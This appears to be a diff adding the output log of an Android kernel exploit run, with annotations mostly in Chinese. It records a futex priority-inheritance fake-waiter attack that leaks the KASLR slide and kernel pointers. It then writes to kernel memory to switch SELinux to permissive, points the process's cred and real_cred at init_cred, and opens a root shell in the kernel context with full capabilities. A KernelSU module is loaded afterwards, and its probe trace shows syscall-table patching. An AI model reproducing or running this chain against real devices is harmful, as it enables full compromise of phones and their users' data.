@@ -1,0 +1,187 @@
+=== v34 start Tue Dec  1 07:27:43     2026 ===
+booted iter=1 (b=)
+booted iter=2 (b=1)
+load iter 1 = 12
+load iter 2 = 18
+load iter 3 = 22
+load iter 4 = 22
+load iter 5 = 21
+load iter 6 = 21
+load iter 7 = 20
+load iter 8 = 20
+load iter 9 = 19
+load iter 10 = 18
+load iter 11 = 17
+load iter 12 = 16
+load iter 13 = 15
+load iter 14 = 14
+load iter 15 = 13
+load iter 16 = 12
+load iter 17 = 11
+load iter 18 = 10
+load iter 19 = 9
+load iter 20 = 9
+LOAD TIMEOUT, go anyway
+../ksu-build/kernelsu_dev.ko: 1 file pushed, 0 skipped. 45.2 MB/s (412352 bytes in 0.009s)
+post_probe.sh: 1 file pushed, 0 skipped. 2.7 MB/s (959 bytes in 0.000s)
+rm: /data/local/ksu_probe.txt: Permission denied
+-rwxr-xr-x 1 shell shell 2144616 2026-12-01 04:20 /data/local/tmp/absmod
+-rw-rw-rw- 1 shell shell  412352 2026-12-01 07:18 /data/local/tmp/kernelsu_dev.ko
+build/perfips: 1 file pushed, 0 skipped. 61.4 MB/s (2145320 bytes in 0.033s)
+loops=107610112
+/data/local/tmp/ips.txt: 1 file pulled, 0 skipped. 38.9 MB/s (4799508 bytes in 0.118s)
+SLIDE_RESULT: SLIDE 28d8200000
+S=28d8200000
+build/prbin: 1 file pushed, 0 skipped. 59.7 MB/s (84432 bytes in 0.001s)
+Tue Dec  1 07:30:31 CST 2026
+[I] futex words C=0x7e9e655000 PI=0x7e9e656000 N=0x7e9e657000
+[I] ops FW=11 FCMP=12 LOCKPI=6 UNLOCKPI=7 PRIVATE=128
+[*] slide=28d8200000 target=ffffffe8eab2d358 fake_lock=ffffffe8eab2d370
+[+] 之前 sysname hex(前40字节) = 4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303[M] main 的 comm = [gm3911]  USEMAIN=1
+[EH] 读 /data/local/tmp/ghost_sen_state 失败 errno=2(No such file or directory)
+[SEN] 上轮状态文件 /data/local/tmp/ghost_sen_state ⇒ senfail=0 (0=干净起步)
+[M1] 观察线程启动 base=4c696e75780000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000[W] 我的 comm = [gh39113913] (相2 靠它在 /proc/sla 里认出自己)
+[W] lock C ret=0 errno=0
+[W] 进 WAIT_REQUEUE_PI 前实测 prio=120
+[O] lock PI ret=0 errno=0
+[V] 靶子线程起来了: tid=14613 comm=[gk39113915] (它不参与 futex/链走, 只自报 uid)
+[*] 幽灵已成形(EDEADLK); 等 W 的 futex 超时
+[W] WAIT_REQUEUE_PI ret=-1 errno=110
+[SEN] enforce 文件基线原文 = [1]
+[MAC:before] /proc/sla/wlan_stats               stat=FAIL mode=0000 uid=-1 gid=-1 | open=-1 errno=13(Permission denied)
+[MAC:before] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=-1 errno=13(Permission denied)
+[MAC:before] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=3 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:before] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] 打之前的 MAC 关卡(应当一格都打不开): 开了 0 格
+[C] 基线 cmdline len=192 = 6c6f675f6275665f6c656e3d324d2072637570646174652e7263755f6578706564697465643d31207263755f6e6f6362733d302d37206b7074693d6f666620636f6e736f6c653d6e756c6c2075736273657269616c5f6e756d6265723d396533626562356220636f6e736f6c652d61743d6e756c6c20636f6e736f6c652d6174636d643d6e756c6c20636f6e736f6c652d6d6f64653d7669766f5f6e6f726d616c5f6d6f646520616e64726f6964626f6f742e756172743d7561727432206669
+[GATE:before] open(/proc/kcore,RDONLY) = -1 errno=2(No such file or directory)
+[GATE:before] open(/sys/kernel/tracing/kprobe_events,RDWR) = -1 errno=13(Permission denied)
+[GATE:before] open(/proc/1/environ,RDONLY) = -1 errno=13(Permission denied)
+[H] 开始 hammer: fake_lock=ffffffe8eab2d370 prio=119 SHAPE=2 载荷字=17 NPH=7
+[h] #1 相0 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[G] 载荷: 5 份假 waiter, 起点字 9..49(步长 10), prio 字=起点+8, SHAPE=2
+[LEAK] sysname 变了: 4c696e7501000000000000000000000000000000d83bc941c0ffffff000000000000000058d3b2eae8ffffffd83bc941c0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a3533204353542032303235000000000000[HIT] 第 1 发之后 sysname 变了(enforce=1):
+4c696e7501000000000000000000000000000000d83bc941c0ffffff000000000000000058d3b2eae8ffffffd83bc941c0ffffff000000000000000000000000006c6f63616c686f73740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000352e342e3238312d71676b692d67303063616133393363646435000000000000000000000000000000000000000000000000000000000000000000000000000000233120534d5020505245454d505420546875204f63742031362031383a35363a35332043[scan] name+20 = ffffffc041c93bd8  <== 候选 S(非镜像)
+[HIT] 泄漏到 S=ffffffc041c93bd8 ⇒ 带=[ffffffc041c93b90,ffffffc041c93d90) 假lock#2=[ffffffc041c93b90,ffffffc041c93bd8)
+[*] S 已知 ⇒ 进相 1(带内假 lock + 幂等指针写)
+[h] #2 相1 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相1(形状2:指针写): 目的=ffffffe8ead18000 值=ffffffe8ead30020 假lock=ffffffc041c93c38 prio=119 fops=ffffffc041c93cd8
+[SEN] ★ 相1 第 1 发: enforce 原文 [1] → [0] ⇒ **那一字节被写动了**
+[MAC:after] /proc/sla/wlan_stats               stat=ok mode=0644 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /dev/ashmem                        stat=ok mode=0666 uid=0 gid=0 | open=7 errno=0(OPEN-OK)
+[MAC:after] /sys/kernel/tracing/tracing_on     stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] /sys/kernel/tracing/buffer_size_kb stat=ok mode=0666 uid=0 gid=3012 | open=7 errno=0(OPEN-OK)  (信息格, 不计入关卡)
+[MAC:after] setxattr(/data/local/tmp/ghost_mac,security.ghost_test) = -1 errno=1(Operation not permitted)
+[SEN] ★★★ 2 道「只有 SELinux 会拦」的关卡放开 ⇒ **MAC 真的失效了** ★★★
+[SLA] 子进程扫完: err=0 命中=2 task=ffffff92946d2300 一致=1 K=0000000000000000 Z1=0000000000000000 Z2=0000000000000000 (wait=0)
+[SLA] main task = ffffff9244e5d780 (hits 2 agree 1) USEMAIN=1
+[SLA] + 几何校验通过: |MTASK-TASK| = 0x4f874b80 (同 slab 邻域)
+[SLA] ★★★ W 的 task_struct = ffffff92946d2300 (2 条记录一致) ⇒ cred 槽 +848 / real_cred 槽 +840
+[SLA] (B) 采信 **算法值** init_cred = ffffffe8eab3d528 (kallsyms@1293d528 + slide=28d8200000)
+      窗口众数 0000000000000000(票 0) 只作对照; 二者不同 ⇒ 众数那条是假阳性(它落在 .rodata, 见 analysis §10) ⇒ 按算法值打
+[SEN] ★★★ TASK=ffffff9244e5d780 ⇒ 相3 写 *(task+0x848)=init_cred (判据: W 自己 getuid)
+[h] #3 相3 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相3(形状2:指针写): 目的=ffffff9244e5dfc8 值=ffffffe8eab3d528 假lock=ffffffc041c93c38 prio=119 fops=ffffffc041c93cd8
+[W] 我这轮自报 tid=14611 getuid()=2000 geteuid()=2000 (seq=3)
+[SEN] 相3(写 task+0x848 = ffffffe8eab3d528): W 自报 uid=-110 euid=0 (seq 2→3) 预言 uid=-110((task+0x840) 的高 32 位) ⇒ ★★★ 定量命中 ⇒ 槽/值/配对写三者全按几何落地(还差补刀相把 uid 清 0)
+[h] #4 相4 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相4(形状1:纯零写): 目的=ffffffe8eab3d52c 值=0000000000000000 假lock=ffffffc041c93c38 prio=119 fops=ffffffc041c93cd8
+[W] 我这轮自报 tid=14611 getuid()=2000 geteuid()=2000 (seq=4)
+[SEN] 相4(纯零写 *(ffffffe8eab3d528+4)=0 还原 uid+gid): W 自报 uid=0 euid=0 (seq 3→4) ⇒ ★★★ **主观 cred 已是 init_cred ⇒ uid0 + 全 caps**(还差 real_cred 那一栏)
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffff9244e5dfc0 值=ffffffe8eab3d528 假lock=ffffffc041c93c38 prio=119 fops=ffffffc041c93cd8
+[W] 我这轮自报 tid=14611 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffe8eab3d528): /proc/14611/status Uid=-110,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-110 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffe8eab3d52c 值=0000000000000000 假lock=ffffffc041c93c38 prio=119 fops=ffffffc041c93cd8
+[W] 我这轮自报 tid=14611 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffe8eab3d528+4)=0): W 自报 uid=0 euid=0 | /proc/14611 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=14613, shellpid=14693)
+KID 14693
+uid=0(root) gid=0(root) groups=0(root) context=u:r:kernel:s0
+init-environ: PATH=/product/bin:/apex/com.android.runtime/bin:/apex/com.android.art/bin:/system_ext/bin:/system/bin:/system/xbin:/odm/
+sla-read: OK
+packages.xml: OK
+getenforce: Permissive
+caps: [X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=14693 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+CapEff:	0000003fffffffff
+Seccomp:	0
+[POST] sh /data/local/tmp/post_probe.sh
+=== PREV probe ===
+P01 enter
+P02 prepare_creds called
+P03 before symres
+P04 after symres
+P05 after selinux_inode_init
+P50 enter syscall_hook_init
+P51 after memset
+P52 after resolve sys_call_table
+P53 table non-null
+P54 before find_ni_syscall_slots
+P54a after resolve ni_syscall
+P55 after find_ni_syscall_slots
+P60 patch_text enter a=ffffffeac830f268 b=8 c=1
+P62 nosync enter a=ffffffeac830f268 b=8 c=1
+P63a kimage_voffset a=ffffffea26200000 b=ffffffeac830f268 c=a210f268
+P63 after phys a=a210f268 b=0 c=0
+P64 after fixmap a=fffffffefe5fe268 b=a210f268 c=0
+P65 after copy a=0 b=0 c=0
+P66 after clear a=0 b=0 c=0
+P67 after nosync a=0 b=0 c=0
+P56 dispatcher installed
+P06 after syscall_hook_init
+P07 after module_blacklist
+P08 after feature_init
+P09 after sulog_init
+P10 after adb_root_init
+P11 after lsm_hook_init
+P12 after selinux_hide_init
+P13 after shell_su_adb_only
+P14 after supercalls_init
+P15 after app_profile_init
+P16 late load branch
+P17 after apply_rules
+P18 after cache_sid
+P19 after setup_ksu_cred
+P20 after escape_to_root
+P21 after allowlist_init
+P22 after load_allow_list
+HM1 enter a=0 b=0 c=0
+HM2/3 kretprobe disabled a=0 b=0 c=0
+HM4 after register 5 hooks a=0 b=0 c=0
+HM5 after register_trace_prio_sys_enter a=0 b=0 c=0
+HM5b before setuid_hook_init a=0 b=0 c=0
+HM6 after setuid_hook_init a=0 b=0 c=0
+HM7 after sucompat_init a=0 b=0 c=0
+HM8 after avc_spoof_init a=0 b=0 c=0
+P23 after hook_manager_init
+P24 after throne_tracker_init
+P25 after observer_init
+P26 after file_wrapper_init
+=== PSTORE ===
+total 0
+=== absmod start ===
+PR RC=255
+=== probe-new ===
+cat: /data/local/ksu_probe.txt: Permission denied
+=== prev ===
+cat: /data/local/prev_probe.txt: No such file or directory
+=== absmod ===
+cat: /data/local/absmod_probe.out: No such file or directory
+=== pr tail ===
+[SEN] ★★★ 两发拿到主观 root ⇒ 接着打相5(real_cred)+相6(补刀), 让 /proc 的 real 栏也归 0
+[h] #5 相5 即将 punch nice=18 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相5(形状2:指针写): 目的=ffffff9244e5dfc0 值=ffffffe8eab3d528 假lock=ffffffc041c93c38 prio=119 fops=ffffffc041c93cd8
+[W] 我这轮自报 tid=14611 getuid()=2000 geteuid()=2000 (seq=5)
+[SEN] 相5(写 task+0x840 = ffffffe8eab3d528): /proc/14611/status Uid=-110,0,0,0 Gid=0,0,0,0 (rc=0) 预言 real=-110 ⇒ ★★★ 客观槽也接上了同一份 cred(再补一发把 uid 擦回 0)
+[h] #6 相6 即将 punch nice=19 (这行之后没有日志=死在这一发的链走里)
+[W] sen 相6(形状1:纯零写): 目的=ffffffe8eab3d52c 值=0000000000000000 假lock=ffffffc041c93c38 prio=119 fops=ffffffc041c93cd8
+[W] 我这轮自报 tid=14611 getuid()=2000 geteuid()=2000 (seq=6)
+[SEN] 相6(第二次纯零写 *(ffffffe8eab3d528+4)=0): W 自报 uid=0 euid=0 | /proc/14611 Uid=0,0,0,0 Gid=0,0,0,0 (rc=0) ⇒ ★★★ W 整个人 = uid0 + gid0 + init_cred 的全 caps
+[SEN] ★★★ 四发全部按预言落地(主观+客观都归位) ⇒ 相7 举证 + 开一条可用的 root 通道
+[V] 我亲自 clone 了两个举证孩子 + 一个会话 shell(tid=14613, shellpid=14693)
+[X] sen 相7(VICTIM+shell): 会话 shell 的孩子 pid=14693 ⇒ 等它(非 tty 时它跑完举证就自己退出)
+done Tue Dec  1 07:32:12     2026
